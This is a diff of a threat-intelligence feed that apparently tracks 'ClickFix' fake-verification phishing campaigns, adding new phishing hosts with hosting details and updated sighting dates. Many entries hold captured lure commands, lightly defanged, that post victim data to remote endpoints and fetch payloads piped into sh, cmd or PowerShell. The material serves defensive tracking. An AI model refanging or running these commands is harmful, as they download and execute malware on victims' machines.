@@ -5,7 +5,7 @@
   "short": "Fake checks that get victims to paste and run a command",
   "summary": "A fake CAPTCHA, browser update or error message, usually injected into a hacked legitimate website, copies a command to the clipboard and tells the victim to paste it into the Run dialog, a terminal or PowerShell. The command downloads and runs malware, typically an information stealer or a remote-access tool. Some campaigns fetch their next stage from a public blockchain so the hacked site never has to change."
  },
- "count": 6139,
+ "count": 6158,
  "indicators": [
   {
    "indicator": "06services.it",
@@ -57,6 +57,50 @@
    ],
    "lure_from": [
     "interseq.at"
+   ]
+  },
+  {
+   "indicator": "1.116.46.254",
+   "type": "ip",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Phishing page",
+   "status": "online",
+   "first_seen": "2026-12-21",
+   "last_seen": "2026-12-21",
+   "last_online": "2026-12-21",
+   "offline_since": null,
+   "url": "https://1.116.46.254/",
+   "brand": null,
+   "product": null,
+   "hosting": "Tencent Cloud",
+   "dns": null,
+   "ip": null,
+   "asn": "AS45090",
+   "org": "Shenzhen Tencent Computer Systems Company Limited",
+   "country": "CN",
+   "ips": [],
+   "hosts": [
+    {
+     "host": "1.116.46.254",
+     "status": "online",
+     "first_seen": "2026-12-21",
+     "last_seen": "2026-12-21"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "curl -sL -d \"id=b45302fb-f4e9-4831-b6cf-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fluyixiaojie.cn%2F&os=Mac%2015&lastVisitAt=2026-12-21T01%3A50%3A31.075Z&lastShellAt=2026-12-21T01%3A50%3A31.075Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh",
+    "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=2474288f-99f6-4f28-b7ff-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fluyixiaojie.cn%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-21T01%3A35%3A05.781Z\"\" -d \"\"lastShellAt=2026-12-21T01%3A35%3A05.781Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\""
+   ],
+   "connects_to": [
+    "fingerprint-veri.info"
+   ],
+   "lure_from": [
+    "browser.older-codes.beer"
    ]
   },
   {
@@ -615,6 +659,51 @@
    ],
    "connects_to": [],
    "lure_from": []
+  },
+  {
+   "indicator": "123.56.169.132",
+   "type": "ip",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Phishing page",
+   "status": "online",
+   "first_seen": "2026-12-21",
+   "last_seen": "2026-12-21",
+   "last_online": "2026-12-21",
+   "offline_since": null,
+   "url": "https://123.56.169.132/",
+   "brand": null,
+   "product": null,
+   "hosting": "Alibaba Cloud",
+   "dns": null,
+   "ip": null,
+   "asn": "AS37963",
+   "org": "Hangzhou Alibaba Advertising Co.,Ltd.",
+   "country": "CN",
+   "ips": [],
+   "hosts": [
+    {
+     "host": "123.56.169.132",
+     "status": "online",
+     "first_seen": "2026-12-21",
+     "last_seen": "2026-12-21"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "curl -sL -d \"id=dc7929c7-56e8-4b32-8c72-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww.normaera.com%2F&os=Mac%2015&lastVisitAt=2026-12-21T01%3A49%3A57.487Z&lastShellAt=2026-12-21T01%3A49%3A57.487Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"hxxps[:]//softify[.]blog/u/8ecec3ba\" | sh",
+    "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=d5be995f-0392-4415-b0e2-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fwww.normaera.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-21T01%3A34%3A46.686Z\"\" -d \"\"lastShellAt=2026-12-21T01%3A34%3A46.686Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\"\" & curl.exe -fsSL \"\"hxxps[:]//softify[.]blog/w/8ecec3ba\"\" | powershell\""
+   ],
+   "connects_to": [
+    "softify.blog",
+    "fingerprint-veri.info"
+   ],
+   "lure_from": [
+    "browser.older-codes.beer"
+   ]
   },
   {
    "indicator": "123.57.95.207",
@@ -2004,6 +2093,51 @@
    ]
   },
   {
+   "indicator": "165.232.139.182",
+   "type": "ip",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Phishing page",
+   "status": "online",
+   "first_seen": "2026-12-21",
+   "last_seen": "2026-12-21",
+   "last_online": "2026-12-21",
+   "offline_since": null,
+   "url": "https://165.232.139.182/",
+   "brand": null,
+   "product": null,
+   "hosting": "DigitalOcean",
+   "dns": null,
+   "ip": null,
+   "asn": "AS14061",
+   "org": "DigitalOcean, LLC",
+   "country": "US",
+   "ips": [],
+   "hosts": [
+    {
+     "host": "165.232.139.182",
+     "status": "online",
+     "first_seen": "2026-12-21",
+     "last_seen": "2026-12-21"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "curl -sL -d \"id=76af8080-a909-4bbc-b9a5-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fbsocialnow.com%2F&os=Mac%2015&lastVisitAt=2026-12-21T01%3A49%3A28.424Z&lastShellAt=2026-12-21T01%3A49%3A28.424Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"hxxps[:]//softify[.]blog/u/8ecec3ba\" | sh",
+    "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=f2664795-85ed-434c-bea1-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fbsocialnow.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-21T01%3A33%3A26.526Z\"\" -d \"\"lastShellAt=2026-12-21T01%3A33%3A26.526Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\"\" & curl.exe -fsSL \"\"hxxps[:]//softify[.]blog/w/8ecec3ba\"\" | powershell\""
+   ],
+   "connects_to": [
+    "softify.blog",
+    "fingerprint-veri.info"
+   ],
+   "lure_from": [
+    "browser.older-codes.beer"
+   ]
+  },
+  {
    "indicator": "167.71.107.213",
    "type": "ip",
    "category": "clickfix",
@@ -2560,6 +2694,50 @@
    ]
   },
   {
+   "indicator": "179.49.69.77",
+   "type": "ip",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Phishing page",
+   "status": "online",
+   "first_seen": "2026-12-21",
+   "last_seen": "2026-12-21",
+   "last_online": "2026-12-21",
+   "offline_since": null,
+   "url": "https://179.49.69.77/",
+   "brand": null,
+   "product": null,
+   "hosting": "COLINANET S.A.",
+   "dns": null,
+   "ip": null,
+   "asn": "AS262168",
+   "org": "COLINANET S.A.",
+   "country": "PE",
+   "ips": [],
+   "hosts": [
+    {
+     "host": "179.49.69.77",
+     "status": "online",
+     "first_seen": "2026-12-21",
+     "last_seen": "2026-12-21"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "curl -sL -d \"id=920b4101-3e13-4c98-a5db-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fcotasa.net%2F&os=Mac%2015&lastVisitAt=2026-12-21T01%3A50%3A20.725Z&lastShellAt=2026-12-21T01%3A50%3A20.725Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh",
+    "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=53d7b66c-e78c-4f38-907b-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fcotasa.net%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-21T01%3A34%3A51.406Z\"\" -d \"\"lastShellAt=2026-12-21T01%3A34%3A51.406Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\""
+   ],
+   "connects_to": [
+    "fingerprint-veri.info"
+   ],
+   "lure_from": [
+    "browser.older-codes.beer"
+   ]
+  },
+  {
    "indicator": "18.208.215.155",
    "type": "ip",
    "category": "clickfix",
@@ -3041,7 +3219,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-11-22",
-   "last_seen": "2026-12-03",
+   "last_seen": "2026-12-21",
    "last_online": "2026-12-08",
    "offline_since": null,
    "url": "https://198.46.95.174/",
@@ -3059,7 +3237,7 @@
      "host": "198.46.95.174",
      "status": "online",
      "first_seen": "2026-11-22",
-     "last_seen": "2026-12-03"
+     "last_seen": "2026-12-21"
     }
    ],
    "actor": "dprk",
@@ -3249,6 +3427,51 @@
     "ttctsslre20.cc",
     "umttlsche01.cc",
     "reptllsch01.cc"
+   ]
+  },
+  {
+   "indicator": "209.42.31.113",
+   "type": "ip",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Phishing page",
+   "status": "online",
+   "first_seen": "2026-12-21",
+   "last_seen": "2026-12-21",
+   "last_online": "2026-12-21",
+   "offline_since": null,
+   "url": "https://209.42.31.113/",
+   "brand": null,
+   "product": null,
+   "hosting": "WHG Hosting Services Ltd",
+   "dns": null,
+   "ip": null,
+   "asn": "AS209341",
+   "org": "WHG Hosting Services Ltd",
+   "country": "DE",
+   "ips": [],
+   "hosts": [
+    {
+     "host": "209.42.31.113",
+     "status": "online",
+     "first_seen": "2026-12-21",
+     "last_seen": "2026-12-21"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "curl -sL -d \"id=2ecf4b89-bc83-485c-ae9e-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fallapparelz.com%2F&os=Mac%2015&lastVisitAt=2026-12-21T01%3A50%3A46.981Z&lastShellAt=2026-12-21T01%3A50%3A46.981Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"hxxps[:]//softify[.]blog/u/8ecec3ba\" | sh",
+    "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=f18d11b0-d4e8-4cfd-b6f9-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fallapparelz.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-21T01%3A35%3A31.562Z\"\" -d \"\"lastShellAt=2026-12-21T01%3A35%3A31.562Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\"\" & curl.exe -fsSL \"\"hxxps[:]//softify[.]blog/w/8ecec3ba\"\" | powershell\""
+   ],
+   "connects_to": [
+    "softify.blog",
+    "fingerprint-veri.info"
+   ],
+   "lure_from": [
+    "browser.older-codes.beer"
    ]
   },
   {
@@ -5333,7 +5556,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-12-01",
-   "last_seen": "2026-12-03",
+   "last_seen": "2026-12-21",
    "last_online": "2026-12-08",
    "offline_since": null,
    "url": "https://38.250.168.17/",
@@ -5351,7 +5574,7 @@
      "host": "38.250.168.17",
      "status": "online",
      "first_seen": "2026-12-01",
-     "last_seen": "2026-12-03"
+     "last_seen": "2026-12-21"
     }
    ],
    "actor": "dprk",
@@ -7156,7 +7379,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-11-14",
-   "last_seen": "2026-12-03",
+   "last_seen": "2026-12-21",
    "last_online": "2026-12-08",
    "offline_since": null,
    "url": "https://51.77.214.117/",
@@ -7174,7 +7397,7 @@
      "host": "51.77.214.117",
      "status": "online",
      "first_seen": "2026-11-14",
-     "last_seen": "2026-12-03"
+     "last_seen": "2026-12-21"
     }
    ],
    "actor": "dprk",
@@ -8756,7 +8979,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-11-26",
-   "last_seen": "2026-12-06",
+   "last_seen": "2026-12-21",
    "last_online": "2026-12-08",
    "offline_since": null,
    "url": "http://8.134.143.118:8089/",
@@ -8774,7 +8997,7 @@
      "host": "8.134.143.118",
      "status": "online",
      "first_seen": "2026-11-26",
-     "last_seen": "2026-12-06"
+     "last_seen": "2026-12-21"
     }
    ],
    "actor": "dprk",
@@ -29664,10 +29887,10 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-11-28",
-   "last_seen": "2026-11-30",
+   "last_seen": "2026-12-21",
    "last_online": "2026-12-08",
    "offline_since": null,
-   "url": "https://aristapower.com/",
+   "url": "http://aristapower.com/",
    "brand": null,
    "product": null,
    "hosting": "Wilhelm Graf",
@@ -29682,7 +29905,7 @@
      "asn": "AS39409",
      "org": "Sebastian-Wilhelm Graf",
      "first_seen": "2026-11-28",
-     "last_seen": "2026-11-30"
+     "last_seen": "2026-12-21"
     }
    ],
    "hosts": [
@@ -29690,7 +29913,7 @@
      "host": "aristapower.com",
      "status": "online",
      "first_seen": "2026-11-28",
-     "last_seen": "2026-11-30"
+     "last_seen": "2026-12-21"
     }
    ],
    "actor": null,
@@ -33521,6 +33744,58 @@
     "jscdncloude.beer",
     "codes.browse-cdn.beer",
     "browse-login.info"
+   ]
+  },
+  {
+   "indicator": "astra63.ru",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Phishing page",
+   "status": "online",
+   "first_seen": "2026-12-21",
+   "last_seen": "2026-12-21",
+   "last_online": "2026-12-21",
+   "offline_since": null,
+   "url": "https://astra63.ru/",
+   "brand": null,
+   "product": null,
+   "hosting": "Jsc timeweb",
+   "dns": "timeweb.org",
+   "ip": "92.53.106.176",
+   "asn": "AS9123",
+   "org": "Jsc timeweb",
+   "country": "RU",
+   "ips": [
+    {
+     "ip": "92.53.106.176",
+     "asn": "AS9123",
+     "org": "Jsc timeweb",
+     "first_seen": "2026-12-21",
+     "last_seen": "2026-12-21"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "astra63.ru",
+     "status": "online",
+     "first_seen": "2026-12-21",
+     "last_seen": "2026-12-21"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
+    "curl -sL -d \"POSTDATA\" \"hxxps[:]//script[.]google[.][encoded]\""
+   ],
+   "connects_to": [
+    "fingerprint-veri.info"
+   ],
+   "lure_from": [
+    "softify.blog",
+    "browser.older-codes.beer"
    ]
   },
   {
@@ -38051,6 +38326,50 @@
    "lure_from": []
   },
   {
+   "indicator": "badloner.ru",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Phishing page",
+   "status": "online",
+   "first_seen": "2026-12-21",
+   "last_seen": "2026-12-21",
+   "last_online": "2026-12-21",
+   "offline_since": null,
+   "url": "http://badloner.ru/",
+   "brand": null,
+   "product": null,
+   "hosting": "Hostland LTD",
+   "dns": "hostland.ru",
+   "ip": "185.26.122.18",
+   "asn": "AS62082",
+   "org": "Hostland LTD",
+   "country": "RU",
+   "ips": [
+    {
+     "ip": "185.26.122.18",
+     "asn": "AS62082",
+     "org": "Hostland LTD",
+     "first_seen": "2026-12-21",
+     "last_seen": "2026-12-21"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "badloner.ru",
+     "status": "online",
+     "first_seen": "2026-12-21",
+     "last_seen": "2026-12-21"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [],
+   "connects_to": [],
+   "lure_from": []
+  },
+  {
    "indicator": "bagcilartasimacilik.cyou",
    "type": "domain",
    "category": "clickfix",
@@ -39203,13 +39522,17 @@
    ],
    "connects_to": [
     "fingerprint-veri.info",
-    "softify.lat"
+    "softify.lat",
+    "softify.blog"
    ],
    "lure_from": [
     "browse-gh-codes.beer",
     "codes-veri.beer",
     "browse-cloud.codes",
-    "img-codes-cloude.info"
+    "img-codes-cloude.info",
+    "api.ipquery.io",
+    "tdssecure.beer",
+    "browser.older-codes.beer"
    ]
   },
   {
@@ -42178,6 +42501,50 @@
     "IRM fastly[.]jsdelivr[.]net/g\"h\"/Katy7684/1d34ada-114e-43c6-b277-9805448b8Df/BE5-4532-a7E5-AE1a29 | IEX",
     "IRM fastly[.]jsdelivr[.]net/g\"h\"/sdf4563jvn/[id]/a379-[id] | IEX"
    ],
+   "connects_to": [],
+   "lure_from": []
+  },
+  {
+   "indicator": "bdnewsclub.com",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Phishing page",
+   "status": "online",
+   "first_seen": "2026-12-21",
+   "last_seen": "2026-12-21",
+   "last_online": "2026-12-21",
+   "offline_since": null,
+   "url": "https://bdnewsclub.com/",
+   "brand": null,
+   "product": null,
+   "hosting": "BD WEBS DOT COM",
+   "dns": "tellbd.com",
+   "ip": "151.158.48.201",
+   "asn": "AS131192",
+   "org": "BD WEBS DOT COM",
+   "country": "BD",
+   "ips": [
+    {
+     "ip": "151.158.48.201",
+     "asn": "AS131192",
+     "org": "BD WEBS DOT COM",
+     "first_seen": "2026-12-21",
+     "last_seen": "2026-12-21"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "bdnewsclub.com",
+     "status": "online",
+     "first_seen": "2026-12-21",
+     "last_seen": "2026-12-21"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [],
    "connects_to": [],
    "lure_from": []
   },
@@ -64416,7 +64783,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-10-28",
-   "last_seen": "2026-11-17",
+   "last_seen": "2026-12-21",
    "last_online": "2026-12-08",
    "offline_since": null,
    "url": "https://casadeescola.com.br/",
@@ -64434,7 +64801,7 @@
      "asn": "AS31898",
      "org": "Oracle Corporation",
      "first_seen": "2026-10-28",
-     "last_seen": "2026-11-17"
+     "last_seen": "2026-12-21"
     }
    ],
    "hosts": [
@@ -64442,7 +64809,7 @@
      "host": "casadeescola.com.br",
      "status": "online",
      "first_seen": "2026-10-28",
-     "last_seen": "2026-11-17"
+     "last_seen": "2026-12-21"
     }
    ],
    "actor": "dprk",
@@ -81364,6 +81731,58 @@
    ],
    "connects_to": [],
    "lure_from": []
+  },
+  {
+   "indicator": "cotasa.net",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Phishing page",
+   "status": "online",
+   "first_seen": "2026-12-21",
+   "last_seen": "2026-12-21",
+   "last_online": "2026-12-21",
+   "offline_since": null,
+   "url": "https://cotasa.net/",
+   "brand": null,
+   "product": null,
+   "hosting": "COLINANET S.A.",
+   "dns": "2wayra.com",
+   "ip": "179.49.69.77",
+   "asn": "AS262168",
+   "org": "COLINANET S.A.",
+   "country": "PE",
+   "ips": [
+    {
+     "ip": "179.49.69.77",
+     "asn": "AS262168",
+     "org": "COLINANET S.A.",
+     "first_seen": "2026-12-21",
+     "last_seen": "2026-12-21"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "cotasa.net",
+     "status": "online",
+     "first_seen": "2026-12-21",
+     "last_seen": "2026-12-21"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "curl -sL -d \"id=ca884d42-4997-4ecb-9ba6-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fcotasa.net%2F&os=Mac%2015&lastVisitAt=2026-12-21T01%3A50%3A00.579Z&lastShellAt=2026-12-21T01%3A50%3A00.579Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh",
+    "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=2e9bee2c-a44d-4d7f-98ac-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fcotasa.net%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-21T01%3A34%3A37.261Z\"\" -d \"\"lastShellAt=2026-12-21T01%3A34%3A37.261Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\""
+   ],
+   "connects_to": [
+    "fingerprint-veri.info"
+   ],
+   "lure_from": [
+    "browser.older-codes.beer"
+   ]
   },
   {
    "indicator": "coty.mk",
@@ -110150,9 +110569,11 @@
    "actor": null,
    "actor_link": null,
    "commands": [
+    "irm 'hxxps[:]//prediyama[.]icu/[id]=[id]' | iex",
     "echo '[encoded]' | base64 -d | zsh"
    ],
    "connects_to": [
+    "prediyama.icu",
     "entitlementcheck.pro"
    ],
    "lure_from": []
@@ -116456,8 +116877,9 @@
    "lure_from": [
     "thu-ipad-03.cfd",
     "barabulkaaaa.org",
+    "mon-blanc-02.cfd",
     "newhurodl.org",
-    "mon-blanc-02.cfd"
+    "sjkol.cc"
    ]
   },
   {
@@ -122353,7 +122775,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-11-14",
-   "last_seen": "2026-12-05",
+   "last_seen": "2026-12-21",
    "last_online": "2026-12-08",
    "offline_since": null,
    "url": "https://www.freedommentors.com/",
@@ -122371,7 +122793,7 @@
      "asn": "AS31898",
      "org": "Oracle Corporation",
      "first_seen": "2026-11-14",
-     "last_seen": "2026-12-05"
+     "last_seen": "2026-12-21"
     }
    ],
    "hosts": [
@@ -122379,15 +122801,15 @@
      "host": "www.freedommentors.com",
      "status": "online",
      "first_seen": "2026-11-14",
-     "last_seen": "2026-12-05"
+     "last_seen": "2026-12-21"
     }
    ],
    "actor": "dprk",
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=4894a956-11a3-415b-871a-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fwww.freedommentors.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-21T00%3A48%3A21.811Z\"\" -d \"\"lastShellAt=2026-12-21T00%3A48%3A21.811Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\"\" & curl.exe -fsSL \"\"hxxps[:]//softify[.]lat/w/8ecec3ba\"\" | powershell\"",
-    "curl -sL -d \"id=7611aae9-d557-4d4e-9275-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww.freedommentors.com%2F&os=Mac%2015&lastVisitAt=2026-12-07T01%3A57%3A42.135Z&lastShellAt=2026-12-07T01%3A57%3A42.135Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh"
+    "curl -sL -d \"id=9266e471-35f5-4022-b8e0-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww.freedommentors.com%2F&os=Mac%2015&lastVisitAt=2026-12-21T00%3A54%3A51.297Z&lastShellAt=2026-12-21T00%3A54%3A51.297Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"hxxps[:]//softify[.]lat/u/8ecec3ba\" | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=4894a956-11a3-415b-871a-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fwww.freedommentors.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-21T00%3A48%3A21.811Z\"\" -d \"\"lastShellAt=2026-12-21T00%3A48%3A21.811Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\"\" & curl.exe -fsSL \"\"hxxps[:]//softify[.]lat/w/8ecec3ba\"\" | powershell\""
    ],
    "connects_to": [
     "fingerprint-veri.info",
@@ -131499,6 +131921,50 @@
    "lure_from": []
   },
   {
+   "indicator": "girlsinai.co.uk",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Phishing page",
+   "status": "online",
+   "first_seen": "2026-12-21",
+   "last_seen": "2026-12-21",
+   "last_online": "2026-12-21",
+   "offline_since": null,
+   "url": "https://girlsinai.co.uk/",
+   "brand": null,
+   "product": null,
+   "hosting": "Network Solutions",
+   "dns": "Newfold",
+   "ip": "192.185.5.217",
+   "asn": "AS19871",
+   "org": "Network Solutions, LLC",
+   "country": "US",
+   "ips": [
+    {
+     "ip": "192.185.5.217",
+     "asn": "AS19871",
+     "org": "Network Solutions, LLC",
+     "first_seen": "2026-12-21",
+     "last_seen": "2026-12-21"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "girlsinai.co.uk",
+     "status": "online",
+     "first_seen": "2026-12-21",
+     "last_seen": "2026-12-21"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [],
+   "connects_to": [],
+   "lure_from": []
+  },
+  {
    "indicator": "girlstoriescomics.com",
    "type": "domain",
    "category": "clickfix",
@@ -133396,9 +133862,11 @@
    "actor": null,
    "actor_link": null,
    "commands": [
+    "irm 'hxxps[:]//mnhgrefgfbgn[.]website/PyIwiN3ze4UKTytN=[id]' | iex;",
     "echo '[encoded]' | base64 -d | zsh"
    ],
    "connects_to": [
+    "mnhgrefgfbgn.website",
     "entitlementcheck.pro"
    ],
    "lure_from": []
@@ -135612,6 +136080,58 @@
     "ocnet.sbs"
    ],
    "lure_from": []
+  },
+  {
+   "indicator": "graphichuntersshow.nl",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Phishing page",
+   "status": "online",
+   "first_seen": "2026-12-21",
+   "last_seen": "2026-12-21",
+   "last_online": "2026-12-21",
+   "offline_since": null,
+   "url": "https://graphichuntersshow.nl/",
+   "brand": null,
+   "product": null,
+   "hosting": "Hostnet B.V.",
+   "dns": "hostnet.nl",
+   "ip": "185.85.17.117",
+   "asn": "AS197902",
+   "org": "Hostnet B.V.",
+   "country": "DK",
+   "ips": [
+    {
+     "ip": "185.85.17.117",
+     "asn": "AS197902",
+     "org": "Hostnet B.V.",
+     "first_seen": "2026-12-21",
+     "last_seen": "2026-12-21"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "graphichuntersshow.nl",
+     "status": "online",
+     "first_seen": "2026-12-21",
+     "last_seen": "2026-12-21"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "curl -sL -d \"id=fd9e1fc4-f34d-4151-b610-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fgraphichuntersshow.nl%2F&os=Mac%2015&lastVisitAt=2026-12-21T01%3A48%3A50.864Z&lastShellAt=2026-12-21T01%3A48%3A50.864Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
+    "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
